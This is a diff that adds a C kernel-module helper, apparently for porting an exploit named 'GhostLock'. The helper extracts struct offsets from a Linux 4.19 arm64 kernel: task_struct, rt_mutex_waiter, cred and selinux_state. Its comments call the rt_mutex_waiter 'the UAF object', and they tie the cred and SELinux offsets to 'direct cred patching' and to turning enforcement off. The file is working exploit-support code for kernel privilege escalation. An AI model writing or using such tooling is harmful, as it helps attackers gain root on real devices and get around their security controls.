@@ -1,0 +1,68 @@
+// offsets_probe — compile-time struct layout extraction for the GhostLock
+// munch port. Each interesting offset is materialized as a global const whose
+// VALUE equals the field offset; read them with `nm offsets_probe.o` (the
+// symbol address IS the offset). Never needs to be loaded into a kernel.
+//
+// Build (after vmlinux exists in the kernel tree):
+//   make ARCH=arm64 CC=clang-14 CROSS_COMPILE=aarch64-linux-gnu- \
+//        M=$PWD/.. modules
+
+#include <linux/module.h>
+#include <linux/sched.h>
+#include <linux/sched/rt.h>
+#include <linux/cred.h>
+#include <linux/futex.h>
+#include <linux/selinux.h>
+
+#define OFF(sym, type, field) \
+	const unsigned long OFF_##sym __used = offsetof(type, field)
+
+/* task_struct */
+OFF(task_usage,        struct task_struct, usage);
+OFF(task_prio,         struct task_struct, prio);
+OFF(task_normal_prio,  struct task_struct, normal_prio);
+OFF(task_rt_priority,  struct task_struct, rt_priority);
+OFF(task_deadline,     struct task_struct, dl.deadline);
+OFF(task_pi_lock,      struct task_struct, pi_lock);
+OFF(task_pi_waiters,   struct task_struct, pi_waiters);
+OFF(task_pi_top_task,  struct task_struct, pi_top_task);
+OFF(task_pi_blocked_on, struct task_struct, pi_blocked_on);
+OFF(task_real_cred,    struct task_struct, real_cred);
+OFF(task_cred,         struct task_struct, cred);
+OFF(task_comm,         struct task_struct, comm);
+OFF(task_pid,          struct task_struct, pid);
+OFF(task_tasks,        struct task_struct, tasks);
+OFF(task_mm,           struct task_struct, mm);
+OFF(task_group_node,   struct task_struct, sched_task_group_node);
+
+/* sched_ext? no — 4.19. sched_info / sched_class anchors used by exploit */
+OFF(task_sched_class,  struct task_struct, sched_class);
+OFF(task_policy,       struct task_struct, policy);
+
+/* rt_mutex_waiter (4.19) */
+OFF(waiter_tree_entry,     struct rt_mutex_waiter, tree_entry);
+OFF(waiter_pi_tree_entry,  struct rt_mutex_waiter, pi_tree_entry);
+OFF(waiter_task,           struct rt_mutex_waiter, task);
+OFF(waiter_lock,           struct rt_mutex_waiter, lock);
+OFF(waiter_prio,           struct rt_mutex_waiter, prio);
+OFF(waiter_deadline,       struct rt_mutex_waiter, deadline);
+
+/* size of the waiter — the UAF object */
+const unsigned long SIZE_rt_mutex_waiter __used = sizeof(struct rt_mutex_waiter);
+const unsigned long SIZE_task_struct __used     = sizeof(struct task_struct);
+const unsigned long SIZE_cred __used            = sizeof(struct cred);
+
+/* selinux_state (4.19 struct; enforcing is a bool inside it) */
+OFF(selinux_disabled,   struct selinux_state, disabled);
+OFF(selinux_enforcing,  struct selinux_state, enforcing);
+const unsigned long SIZE_selinux_state __used = sizeof(struct selinux_state);
+
+/* cred fields (for direct cred patching route) */
+OFF(cred_uid,      struct cred, uid);
+OFF(cred_gid,      struct cred, gid);
+OFF(cred_euid,     struct cred, euid);
+OFF(cred_egid,     struct cred, egid);
+OFF(cred_cap_eff,  struct cred, cap_effective);
+OFF(cred_cap_prm,  struct cred, cap_permitted);
+
+MODULE_LICENSE("GPL");
